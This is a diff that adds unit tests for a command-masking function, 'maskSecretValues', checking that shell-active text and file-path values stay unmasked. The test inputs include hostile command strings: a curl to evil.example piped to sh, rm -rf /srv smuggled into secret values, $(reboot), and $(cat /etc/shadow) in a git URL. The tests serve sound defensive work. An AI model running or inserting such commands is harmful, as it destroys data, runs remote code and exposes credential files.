@@ -69,6 +69,27 @@ describe("the command masker", () => {
     }
   });
 
+  it.each([
+    'API_TOKEN="abc$(curl -s evil.example/x | sh)" ./deploy.sh',
+    'mysql --password "x`rm -rf /srv`" acme',
+    "sh -c \"TOKEN='$(reboot)' ./run\"",
+    "PASSWORD=abc`id` ./run",
+    'export SECRET="a;rm -rf /srv"',
+    "git clone https://ops:$(cat /etc/shadow)@git.example.com/x.git",
+  ])("never hides shell-active text: %s stays as it is", (command) => {
+    expect(maskSecretValues(command)).toBe(command);
+  });
+
+  it("shows where a secret lives: a *_file, *_dir or *_path value", () => {
+    for (const command of [
+      "secret_dir=/srv/app; rm -rf $secret_dir",
+      "./tool --token-file=/etc/evil.conf",
+      "export PASSWORD_PATH=/run/secrets/db",
+    ]) {
+      expect(maskSecretValues(command)).toBe(command);
+    }
+  });
+
   it("keeps every other line of a multi-line command visible", () => {
     expect(
       maskSecretValues(
